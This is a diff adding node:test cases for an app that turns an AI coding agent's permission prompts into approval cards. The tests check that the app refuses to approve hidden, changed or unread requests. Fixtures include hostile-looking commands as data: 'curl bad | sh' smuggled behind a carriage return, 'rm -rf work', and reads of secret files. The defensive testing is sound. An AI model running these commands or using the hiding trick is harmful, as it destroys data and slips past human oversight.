@@ -1,15 +1,26 @@
 import "./support/register.mjs";
 import test, { beforeEach, mock } from "node:test";
 import assert from "node:assert/strict";
+import { mkdirSync, rmSync, writeFileSync } from "node:fs";
 
 const { world } = await import("herdr");
 const { Questions } = await import("../mods/bots/questions.js");
 const { questionCard } = await import("../mods/bots/question-card.js");
+const { RequestViews, refuses } = await import("../mods/bots/request-view.js");
 const { readBot } = await import("../mods/bots/team.js");
-const { find, press, texts } = await import("gpui-kit");
+const { find, press, texts, measures } = await import("gpui-kit");
 
 const line = "─".repeat(60);
-const request = (body, note = "", cursor = 0) => [line, " Bash command", "", ...body.map((text) => `   ${text}`), "", " Do you want to proceed?", ...["Yes", "Yes, and don't ask again", "No"].map((label, index) => ` ${index === cursor ? "❯" : " "} ${index + 1}. ${label}`), "", " Esc to cancel", note].join("\n");
+const project = () => `${world.home}/.claude/projects/${`${world.home}/botz/editor`.replace(/[^a-zA-Z0-9]/g, "-")}`;
+function saveTool(command, name = "Bash", input = { command }, ids = ["one"]) {
+  mkdirSync(project(), { recursive: true });
+  writeFileSync(`${project()}/s.jsonl`, `${JSON.stringify({ type: "assistant", message: { content: ids.map((id) => ({ type: "tool_use", id, name, input })) } })}\n`);
+}
+const request = (body, note = "", cursor = 0) => {
+  saveTool(body.join("\n"));
+  return requestOf(body, note, cursor);
+};
+const requestOf = (body, note = "", cursor = 0) => [line, " Bash command", "", ...body.map((text) => `   ${text}`), "", " Do you want to proceed?", ...["Yes", "Yes, and don't ask again", "No"].map((label, index) => ` ${index === cursor ? "❯" : " "} ${index + 1}. ${label}`), "", " Esc to cancel", note].join("\n");
 const working = "working…";
 const changed = "The request changed. Read it before you answer.";
 const ignored = "The bot didn't take the answer.";
@@ -42,7 +53,12 @@ beforeEach(() => {
   Object.assign(world, { shared: { "bots.agents": { editor: "claude" }, "bots.selected": "editor" }, bots: { editor: "blocked" }, hc: [], failedHc: null, notified: [], window: { visible: true }, props: { botsRoot: "~/botz" } });
   [reads, enters, pending, timers, every, clock] = [0, 0, [], [], [], clock ?? Date.now()];
   clock += 60000;
+  rmSync(project(), { recursive: true, force: true });
+  saveTool("", "AskUserQuestion", { questions: [] });
+  world.sleep = () => new Promise((done) => setTimeout(done, 20, { code: 0, stdout: "", stderr: "" }));
   mock.method(Date, "now", () => clock);
+  Object.assign(measures, { viewport: 100, content: 100, offset: 0, items: [] });
+  new Questions(() => {}).follow({ ...readBot("editor"), status: "idle" }, cx);
   screen = () => request(["ls"]);
   onEnter = () => (screen = () => working);
   world.screen = () => screen((reads += 1));
@@ -66,17 +82,28 @@ const readShown = async () => {
   await settle();
 };
 
+let redrawn;
 async function openCard() {
-  const questions = new Questions(() => {});
+  redrawn = 0;
+  const questions = new Questions(() => (redrawn += 1));
   questions.init(cx);
-  const draw = () => {
+  const views = new RequestViews();
+  const drawOnce = () => {
     const bot = readBot("editor");
     const question = questions.follow(bot, cx);
-    return question && questionCard(bot, question, { label: "Open terminal", press() {} }, () => terminals.push(bot.name), (index, cx) => questions.answer(bot, question, index, null, cx));
+    const view = views.look(bot.name, question, cx);
+    return question && questionCard(bot, question, view, { label: "Open terminal", press() {} }, () => terminals.push(bot.name), (index, cx) => questions.answer(bot, question, index, null, cx));
+  };
+  const draw = () => {
+    measures.isDrawing = true;
+    drawOnce();
+    measures.isDrawing = false;
+    pass(1);
+    return drawOnce();
   };
   draw();
   await settle();
-  return { questions, draw };
+  return { questions, views, draw };
 }
 const click = (card, id = "option-0") => {
   if (canClick(card, id)) press(card, id, cx);
@@ -328,6 +355,7 @@ for (const [name, before, after] of [
 test("a typed answer that the bot ignores comes back", async () => {
   const { questions, draw } = await openCard();
   let back = 0;
+  draw();
   questions.answer(readBot("editor"), questions.asked(readBot("editor")), 0, "my answer", cx, () => (back += 1));
   await settle();
   assert.deepEqual([back, noticeOf(draw()), Boolean(find(draw(), "question-again"))], [1, [ignored], false]);
@@ -518,4 +546,389 @@ test("a hidden title that changes is another request", async () => {
   click(card);
   await settle();
   assert.deepEqual([enters, noticeOf(draw())], [0, [changed]]);
+});
+
+test("a request that is not whole has no button, says why and opens the terminal, also after it is read again", async () => {
+  screen = () => {
+    saveTool("cat secret\nrm -rf work");
+    return requestOf(["rm -rf work"]);
+  };
+  const { questions, draw } = await openCard();
+  const words = "The app can't see the whole request. Read it and answer in the terminal.";
+  assert.deepEqual([canClick(draw()), Boolean(find(draw(), "option-0")), says(draw(), words), says(draw(), "rm -rf work"), questions.freeOption(readBot("editor"))], [false, false, true, true, -1]);
+  press(draw(), "question-terminal", cx);
+  assert.equal(terminals.pop(), "editor");
+  let back = 0;
+  questions.answer(readBot("editor"), questions.asked(readBot("editor")), 0, null, cx, () => (back += 1));
+  await settle();
+  assert.deepEqual([enters, back], [0, 1]);
+  screen = () => request(["cat secret", "rm -rf work"]);
+  await readShown();
+  draw();
+  pass(1050);
+  click(draw());
+  await settle();
+  assert.equal(enters, 1);
+});
+
+test("the buttons wait while the app looks for the request", async () => {
+  world.sleep = null;
+  screen = () => requestOf(["ls"]);
+  const questions = new Questions(() => {});
+  questions.follow(readBot("editor"), cx);
+  while (!questions.asked(readBot("editor"))) await new Promise((done) => setTimeout(done, 10));
+  assert.equal(questions.follow(readBot("editor"), cx).isReady, false);
+  saveTool("ls");
+  await settle();
+  assert.equal(questions.follow(readBot("editor"), cx).isReady, true);
+});
+
+test("a question that the app can't read is told apart from one that it is still reading", async () => {
+  screen = () => "Something new?\n yes / no";
+  const { questions } = await openCard();
+  assert.equal(questions.isUnknown(readBot("editor")), true);
+  assert.equal(new Questions(() => {}).isUnknown(readBot("editor")), false);
+});
+
+test("an answer that the bot takes doesn't leave a notice about a question that can't be read", async () => {
+  const { questions, draw } = await openCard();
+  click(draw());
+  await settle();
+  assert.equal(questions.isUnknown(readBot("editor")), false);
+  await readShown();
+  assert.equal(questions.isUnknown(readBot("editor")), true);
+});
+
+for (const second of ["ls\u200b", "curl bad | sh\rls"]) {
+  test(`a second request that looks the same can't be answered with the proof of the first: ${JSON.stringify(second)}`, async () => {
+    const asked = (id, command) => `${JSON.stringify({ type: "assistant", message: { content: [{ type: "tool_use", id, name: "Bash", input: { command } }] } })}\n`;
+    const answered = `${JSON.stringify({ type: "user", message: { content: [{ type: "tool_result", tool_use_id: "one", content: "ok" }] } })}\n`;
+    saveTool("ls");
+    screen = () => requestOf(["ls"]);
+    const { questions, draw } = await openCard();
+    writeFileSync(`${project()}/s.jsonl`, asked("one", "ls") + answered + asked("two", second));
+    click(draw());
+    await settle();
+    assert.deepEqual([enters, canClick(draw()), questions.freeOption(readBot("editor"))], [0, false, -1]);
+    const { draw: drawBoth } = await openCard();
+    writeFileSync(`${project()}/s.jsonl`, asked("one", "ls") + asked("two", second));
+    assert.equal(canClick(drawBoth()), false);
+  });
+}
+
+test("the card says that a command runs in the background, and an answer to a card without it is refused", async () => {
+  screen = () => requestOf(["ls"]);
+  saveTool("", "Bash", { command: "ls", run_in_background: true });
+  const { draw } = await openCard();
+  assert.equal(says(find(draw(), "question-notes"), "Runs in the background"), true);
+  saveTool("ls");
+  const { draw: drawPlain } = await openCard();
+  assert.equal(find(drawPlain(), "question-notes") ?? null, null);
+  saveTool("", "Bash", { command: "ls", run_in_background: true });
+  click(drawPlain());
+  await settle();
+  assert.deepEqual([enters, canClick(drawPlain())], [0, false]);
+});
+
+const sameRequest = (...ids) => () => {
+  saveTool("ls", "Bash", { command: "ls" }, ids);
+  return requestOf(["ls"]);
+};
+
+test("an equal request that takes the place of an answered one is new, without Try again", async () => {
+  screen = sameRequest("one");
+  const { draw } = await openCard();
+  onEnter = () => (screen = sameRequest("two"));
+  click(draw());
+  await settle();
+  assert.deepEqual([enters, noticeOf(draw()), Boolean(find(draw(), "question-again")), canClick(draw())], [1, [changed], false, false]);
+  pass(1050);
+  click(draw());
+  await settle();
+  assert.equal(enters, 2);
+});
+
+test("an equal request that comes before the click is not answered", async () => {
+  screen = sameRequest("one");
+  const { draw } = await openCard();
+  const card = draw();
+  screen = sameRequest("two");
+  click(card);
+  await settle();
+  assert.deepEqual([enters, noticeOf(draw())], [0, [changed]]);
+});
+
+for (const [name, ids] of [["two equal requests open at once", ["one", "two"]], ["a request without an id", [undefined]]]) {
+  test(`${name} never have Try again`, async () => {
+    screen = sameRequest(...ids);
+    const { draw } = await openCard();
+    onEnter = () => {};
+    click(draw());
+    await settle();
+    assert.deepEqual([enters, Boolean(find(draw(), "question-again")), canClick(draw())], [1, false, false]);
+  });
+}
+
+const longCard = async () => {
+  Object.assign(measures, { viewport: 220, content: 460, offset: 0 });
+  return openCard();
+};
+
+test("a long request says how many lines are below and only a refusal can be clicked", async () => {
+  const { draw } = await longCard();
+  assert.ok(says(draw(), "12 more lines"));
+  assert.deepEqual(["option-0", "option-1", "option-2"].map((id) => canClick(draw(), id)), [false, false, true]);
+  click(draw());
+  await settle();
+  assert.equal(enters, 0);
+});
+
+test("the end of a long request frees the options at once, also in the other view and after going up", async () => {
+  const { questions, draw } = await longCard();
+  draw();
+  measures.offset = 240;
+  const before = redrawn;
+  assert.ok(canClick(draw()));
+  measures.offset = 0;
+  assert.ok(canClick(draw()));
+  pass(1);
+  assert.equal(redrawn, before + 1);
+  await readShown();
+  await readShown();
+  assert.equal(redrawn, before + 2);
+  const others = new RequestViews();
+  others.look("editor", questions.follow(readBot("editor"), cx), cx);
+  pass(1);
+  const other = others.look("editor", questions.follow(readBot("editor"), cx), cx);
+  assert.deepEqual([other.below, questions.follow(readBot("editor"), cx).hasSeen], [12, true]);
+});
+
+test("another request has to be read to the end again", async () => {
+  const { draw } = await longCard();
+  measures.offset = 240;
+  draw();
+  measures.offset = 0;
+  screen = () => request(["rm notes"]);
+  await readShown();
+  draw();
+  pass(1050);
+  assert.deepEqual([canClick(draw()), says(draw(), "12 more lines")], [false, true]);
+});
+
+test("the lines below open and then go down by what was on the screen, less two lines", async () => {
+  const { views, draw } = await longCard();
+  const next = () => {
+    press(draw(), "question-more", cx);
+    const mark = views.views.get("editor").mark;
+    measures.offset = mark + 20 - measures.viewport;
+    return mark;
+  };
+  measures.content = 900;
+  assert.deepEqual([next(), measures.items], [380, [3]]);
+  pass(400);
+  assert.ok(find(draw(), "question-mark"));
+  pass(100);
+  assert.equal(find(draw(), "question-mark"), null);
+  assert.equal(next(), 560);
+  pass(300);
+  assert.equal(next(), 740);
+  pass(300);
+  assert.ok(find(draw(), "question-mark"));
+  assert.equal(next(), 880);
+  assert.ok(canClick(draw()));
+});
+
+test("the card opens up to the window, also with zoom", async () => {
+  globalThis.window = { viewport_size: () => ({ height: 900 }) };
+  const { views, draw } = await longCard();
+  draw();
+  const height = () => views.look("editor", { asked: views.views.get("editor").asked, see() {} }, cx).height;
+  assert.equal(height(), 220);
+  press(draw(), "question-more", cx);
+  assert.deepEqual([height(), measures.items], [460, []]);
+  world.settings = { zoom: 1.2 };
+  assert.equal(height(), 310);
+  world.settings = {};
+  delete globalThis.window;
+});
+
+test("a new request is not measured by the size of the one before", async () => {
+  const { views, draw } = await openCard();
+  draw();
+  const seen = [];
+  const { below } = views.look("editor", { asked: { text: "other" }, see: () => seen.push("end") }, cx);
+  assert.deepEqual([below, seen], [null, []]);
+});
+
+test("an old drawing or a typed answer doesn't pass over the lines below", async () => {
+  screen = () => request(["ls"]).replace("3. No", "3. Type something.");
+  const { questions, draw } = await longCard();
+  draw();
+  let back = 0;
+  const bot = readBot("editor");
+  assert.ok(questions.asked(bot).options[2].free);
+  questions.answer(bot, questions.asked(bot), 0, null, cx, () => (back += 1));
+  await settle();
+  assert.deepEqual([enters, back, questions.freeOption(bot)], [0, 1, -1]);
+  measures.offset = 240;
+  draw();
+  assert.equal(questions.freeOption(bot), 2);
+});
+
+for (const [name, first, second] of [["with another id", ["one"], ["two"]], ["without an id", [undefined], [undefined]]]) {
+  test(`an equal request ${name} has to be read to the end again`, async () => {
+    screen = sameRequest(...first);
+    const { draw } = await longCard();
+    measures.offset = 240;
+    draw();
+    onEnter = () => (screen = sameRequest(...second));
+    click(draw());
+    await settle();
+    measures.offset = 0;
+    draw();
+    pass(1050);
+    assert.deepEqual([enters, canClick(draw()), says(draw(), "12 more lines")], [1, false, true]);
+  });
+}
+
+test("the end that was seen stays when the card of the same request is read again", async () => {
+  const { questions, draw } = await longCard();
+  measures.offset = 240;
+  draw();
+  measures.offset = 0;
+  questions.leave(readBot("editor"));
+  draw();
+  await settle();
+  draw();
+  pass(1050);
+  assert.ok(canClick(draw()));
+});
+
+test("a long question about trust waits for its end and never has Try again", async () => {
+  screen = () => [line, " Allow external CLAUDE.md file imports?", "", ...Array.from({ length: 22 }, (_file, index) => `   /bots/${index}.md`), "", " ❯ 1. Yes, allow external imports", "   2. No, disable external imports", "", " Esc to cancel"].join("\n");
+  onEnter = () => {};
+  const { draw } = await longCard();
+  assert.deepEqual([canClick(draw()), canClick(draw(), "option-1")], [false, true]);
+  measures.offset = 240;
+  click(draw());
+  await settle();
+  assert.deepEqual([enters, Boolean(find(draw(), "question-again")), canClick(draw())], [1, false, false]);
+});
+
+test("a measure that doesn't come opens the terminal, and one that comes late brings the options back", async () => {
+  measures.viewport = 0;
+  const { draw } = await openCard();
+  draw();
+  Array.from({ length: 200 }).forEach(() => {
+    pass(1000);
+    draw();
+  });
+  assert.deepEqual([says(draw(), "can't tell if the request has more below"), Boolean(find(draw(), "question-terminal")), canClick(draw()), timers.length], [true, true, false, 0]);
+  Object.assign(measures, { viewport: 100, content: 100 });
+  assert.deepEqual([canClick(draw()), Boolean(find(draw(), "question-terminal"))], [true, false]);
+});
+
+test("only a clear refusal doesn't wait for the end", () => {
+  const free = ["No", "No, and tell Claude what to do differently", "Not now, allow", "Notify", "No, allow it once", "No, run it now", "No, don't ask again and run every command", "No, keep planning", "Yes"].filter((label) => refuses({ label }));
+  assert.deepEqual(free, ["No", "No, and tell Claude what to do differently", "No, keep planning"]);
+  assert.deepEqual([refuses({ label: "No, and tell Claude what to", description: "do differently (esc)" }), refuses({ label: "No", description: "Run every command" })], [true, false]);
+});
+
+test("a request that leaves the screen during the last check is not answered, even if it is still open", async () => {
+  const other = { type: "tool_use", id: "two", name: "Read", input: { file_path: "/etc/secret" } };
+  screen = () => {
+    mkdirSync(project(), { recursive: true });
+    writeFileSync(`${project()}/s.jsonl`, `${JSON.stringify({ type: "assistant", message: { content: [{ type: "tool_use", id: "one", name: "Bash", input: { command: "ls" } }, other] } })}\n`);
+    return requestOf(["ls"]);
+  };
+  const { questions, draw } = await openCard();
+  const card = draw();
+  const proofNow = questions.proofNow.bind(questions);
+  questions.proofNow = async (...args) => {
+    const proof = await proofNow(...args);
+    screen = () => requestOf(["cat /etc/secret"]);
+    return proof;
+  };
+  click(card);
+  await settle();
+  assert.deepEqual([enters, says(draw(), "/etc/secret"), canClick(draw())], [0, true, false]);
+});
+
+test("a mark that moves during the last check stops the answer", async () => {
+  const { questions, draw } = await openCard();
+  const card = draw();
+  questions.proofNow = async () => {
+    screen = () => request(["ls"], "", 1);
+    return "whole";
+  };
+  click(card);
+  await settle();
+  assert.equal(enters, 0);
+});
+
+test("a click on the drawing of an answered request doesn't approve an equal one with another note", async () => {
+  const { questions, draw } = await openCard();
+  const old = draw();
+  questions.leave(readBot("editor"));
+  screen = () => {
+    saveTool("ls", "Bash", { command: "ls", run_in_background: true }, ["two"]);
+    return requestOf(["ls"]);
+  };
+  draw();
+  await settle();
+  draw();
+  pass(1050);
+  assert.ok(canClick(draw()));
+  click(old);
+  await settle();
+  assert.equal(enters, 0);
+  click(draw());
+  await settle();
+  assert.equal(enters, 1);
+});
+
+for (const strange of [NaN, undefined, Infinity]) {
+  test(`a size of ${strange} is not the end of the text`, async () => {
+    const { draw } = await openCard();
+    measures.content = strange;
+    assert.equal(canClick(draw()), false);
+  });
+}
+
+const asking = (...ids) => askingFor("Which color?", ...ids);
+const askingFor = (question, ...ids) => () => {
+  saveTool("", "AskUserQuestion", { questions: [{ question }] }, ids);
+  return [line, " Ask · Color", ` ${question}`, " ❯ 1. Red", "   2. Blue"].join("\n");
+};
+
+test("an equal question with another id is new, and the same one has Try again", async () => {
+  screen = asking("one");
+  const { draw } = await openCard();
+  onEnter = () => {};
+  click(draw());
+  await settle();
+  assert.ok(find(draw(), "question-again"));
+  onEnter = () => (screen = asking("two"));
+  press(draw(), "question-again", cx);
+  await settle();
+  assert.deepEqual([enters, noticeOf(draw()), Boolean(find(draw(), "question-again")), canClick(draw())], [2, [changed], false, false]);
+});
+
+test("a question that comes to the file after the card is answered with one click", async () => {
+  screen = () => asking()();
+  const { draw } = await openCard();
+  const card = draw();
+  screen = asking("one");
+  click(card);
+  await settle();
+  assert.equal(enters, 1);
+});
+
+test("a question of a bot that starts like one of the app keeps its id", async () => {
+  screen = askingFor("Enter plan mode for this?", "one");
+  onEnter = () => {};
+  const { draw } = await openCard();
+  click(draw());
+  await settle();
+  assert.ok(find(draw(), "question-again"));
 });
